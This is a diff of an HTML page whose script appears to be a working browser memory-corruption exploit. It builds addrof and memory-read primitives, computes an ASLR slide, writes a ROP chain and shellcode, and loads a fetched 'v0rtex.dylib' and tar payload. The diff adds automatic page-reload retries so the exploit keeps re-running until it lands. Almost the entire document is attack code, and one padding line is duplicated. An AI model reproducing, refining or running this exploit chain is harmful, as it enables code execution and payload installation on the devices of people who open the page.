@@ -1,6 +1,12 @@
-<!doctype html><html><head><meta charset="utf-8"></head><body><h3 id="s">x</h3>
+<!doctype html><html><head><meta charset="utf-8"></head><body style="background:#000;color:#eee;font:16px -apple-system,Helvetica"><meta name="viewport" content="width=device-width"><h3 id="s" style="margin:12px;font-weight:400;word-break:break-all">loading</h3>
 <script>
-function mark(m){ try{ var x=new XMLHttpRequest(); x.open('GET','/log?d='+encodeURIComponent(m),false); x.send(); }catch(e){} }
+function mark(m){ try{ var e=document.getElementById('s'); if(e) e.textContent=m; }catch(_){} }
+function retry(why){
+  var m=/[?&]a=(\d+)/.exec(location.search), n=m?+m[1]:0;
+  if(n>=20){ mark('GIVEUP '+why); return; }
+  mark('RETRY '+why+' '+(n+1));
+  setTimeout(function(){ location.replace('run_s1.html?a='+(n+1)+'&x='+Date.now()); }, 400);
+}
 window.onerror=function(m,u,l){ mark('ONERROR '+m+' @'+l); return true; };
 </script>
 <script>var CVE7117_NOAUTO=1;</script>
@@ -11,9 +17,11 @@ window.onerror=function(m,u,l){ mark('ONERROR '+m+' @'+l); return true; };
   function fn(addr,go){ var x=addr; if(go) new x(x=function(){}); }
   function g(x){ return x*3+1; }
 
-    // --- fetch the bootstrap payload (same origin) before the exploit ---
+    // --- fetch synchronously: the async variant changes the heap layout ---
     var names=['__procyon.tar'];
+    var dylibName='v0rtex.dylib?v=1795198533';
     var parts=[],total=0,fetchOk=true;
+    mark('FETCH');
     for(var fi=0;fi<names.length;fi++){
       var xhr=new XMLHttpRequest(); xhr.open('GET',names[fi],false);
       xhr.overrideMimeType('text/plain; charset=x-user-defined');
@@ -21,16 +29,19 @@ window.onerror=function(m,u,l){ mark('ONERROR '+m+' @'+l); return true; };
       if(xhr.status!==200||xhr.responseText==null){ fetchOk=false; mark('XHR status '+xhr.status+' '+names[fi]); break; }
       var txt=xhr.responseText, dd=new Uint8Array(txt.length);
       for(var bi=0;bi<txt.length;bi++) dd[bi]=txt.charCodeAt(bi)&255;
+      txt=null;
       parts.push([names[fi],dd]); total+=4+names[fi].length+4+dd.length;
     }
-    var dylibName='v0rtex.dylib?v=1795198533';
+    mark('TAR '+total);
     var dx=new XMLHttpRequest(); dx.open('GET',dylibName,false);
     dx.overrideMimeType('text/plain; charset=x-user-defined');
     try{ dx.send(); }catch(e){ fetchOk=false; mark('XHR dylib '+e); }
     if(dx.status!==200||dx.responseText==null){ fetchOk=false; mark('XHR dylib status '+dx.status); }
     var dtxt=dx.responseText||'', dylibBuf=new Uint8Array(dtxt.length);
     for(var di2=0;di2<dtxt.length;di2++) dylibBuf[di2]=dtxt.charCodeAt(di2)&255;
+    dtxt=null;
     window.__tessera_dylib=dylibBuf;
+    dylibBuf=(function(b){var n=V0MAP.size+0x2000;if(b.length>=n)return b;var x=new Uint8Array(n);x.set(b);return x;})(dylibBuf);
     dylibBuf=(function(b){var n=V0MAP.size+0x2000;if(b.length>=n)return b;var x=new Uint8Array(n);x.set(b);return x;})(dylibBuf);
     mark('DYLIB '+dylibBuf.length);
     var payload=new Uint8Array(total),po=0;
@@ -41,10 +52,14 @@ window.onerror=function(m,u,l){ mark('ONERROR '+m+' @'+l); return true; };
       var dl=dd.length;
       payload[po++]=dl&255;payload[po++]=(dl>>8)&255;payload[po++]=(dl>>16)&255;payload[po++]=(dl>>24)&255;
       for(var di=0;di<dl;di++)payload[po++]=dd[di];
+      parts[pi][1]=null;
     }
     window.__tessera_payload=payload;
     mark('PAYLOAD '+payload.length+' '+fetchOk);
-    if(!fetchOk){ mark('RESULT nofetch'); return; }
+    if(!fetchOk){ retry('nofetch'); return; }
+    RUN(payload, dylibBuf);
+
+    function RUN(payload, dylibBuf){
   try {
     mark('START');
     var ws=0; for (var i=0;i<20000;i++) ws += g(i);
@@ -53,23 +68,23 @@ window.onerror=function(m,u,l){ mark('ONERROR '+m+' @'+l); return true; };
     mark('A0');
     var s=G.addrofSetup([probe,g],[0x5151,0x5252]);
     mark('A1 '+(s?'ok':'fail'));
-    if(!s){ mark('RESULT noland'); return; }
+    if(!s){ retry('noland'); return; }
     var s2=G.addrofSetup([payload,dylibBuf],[0x6161,0x6262]);
     mark('A1b '+(s2?'ok':'fail'));
-    if(!s2){ mark('RESULT noland2'); return; }
+    if(!s2){ retry('noland2'); return; }
     s.probe=probe; G.readSetup();
     var phdr0=G.readBytes(s2.obj0,32);
     var dhdr0=G.readBytes(s2.obj1,32);
     var hdr=G.readBytes(s.obj0,32);
     mark('A2 '+(hdr?'hdr':'nohdr'));
-    if(!hdr){ mark('RESULT noread'); return; }
+    if(!hdr){ retry('noread'); return; }
     var w=function(i){return (hdr[i]|(hdr[i+1]<<8)|(hdr[i+2]<<16)|(hdr[i+3]<<24))>>>0;};
     var p=w(16);
     var ww=function(h,i){return (h[i]|(h[i+1]<<8)|(h[i+2]<<16)|(h[i+3]<<24))>>>0;};
     var payloadData=phdr0?ww(phdr0,16):0;
     var dylibData=dhdr0?ww(dhdr0,16):0;
     mark('ADDRS p='+G.H(payloadData)+' d='+G.H(dylibData)+' dl='+dylibBuf.length);
-    if(!dylibData){ mark('RESULT noaddr'); return; }
+    if(!payloadData||!dylibData){ retry('noaddr'); return; }
     var structPtr=G.rd32(s.obj0), ci=G.rd32((structPtr+44)>>>0), destroy=G.rd32((ci+12)>>>0);
     var slide=(destroy-0x1e80d00f)>>>0;
     mark('A3 p='+G.H(p)+' slide='+G.H(slide));
@@ -95,6 +110,11 @@ window.onerror=function(m,u,l){ mark('ONERROR '+m+' @'+l); return true; };
     var gCode=G.rd32((gJc+12)>>>0);
     var gOff=((gCode & ~1) - poolStart)>>>0;
     mark('A4 jwf='+G.H(jwf)+' pool='+G.H(poolStart)+' code='+G.H(gCode)+' off='+G.H(gOff));
+    if ((dylibData & 0xfff) !== 0) {
+      mark('ALIGNBAD '+G.H(dylibData)+' - close this tab and open the page again');
+      return;
+    }
+    mark('IMGOK '+G.H(dylibData));
     for (var i=0;i<1024;i++) probe[i]=0;
     var fstruct=(p+0x400)>>>0, fclass=(p+0x500)>>>0, rop=(p+0x600)>>>0, sc=(p+0x800)>>>0;
     probe[0]=fstruct; probe[1]=0x00080000; probe[7]=rop; probe[8]=popg;
@@ -118,7 +138,7 @@ window.onerror=function(m,u,l){ mark('ONERROR '+m+' @'+l); return true; };
     scw[200]=V0MAP.textend;
     scw[201]=V0MAP.datasize;
     scw[202]=0x1802;
-    scw[203]=((poolStart + 0x1000000 - 0x20000)>>>0);
+    scw[203]=dylibData>>>0;
     for (var i=0;i<scw.length;i++) probe[(0x800/4)+i]=scw[i];
     var G1=((0x1a0e003e+slide)|1)>>>0;
     var G2=((0x1b0e1bf8+slide)|1)>>>0;
@@ -139,6 +159,7 @@ window.onerror=function(m,u,l){ mark('ONERROR '+m+' @'+l); return true; };
     fn(p,true);
     mark('SURVIVED');
   } catch(e){ mark('EX '+(''+e).slice(0,80)); }
+  }
 })();
 </script>
 </body></html>
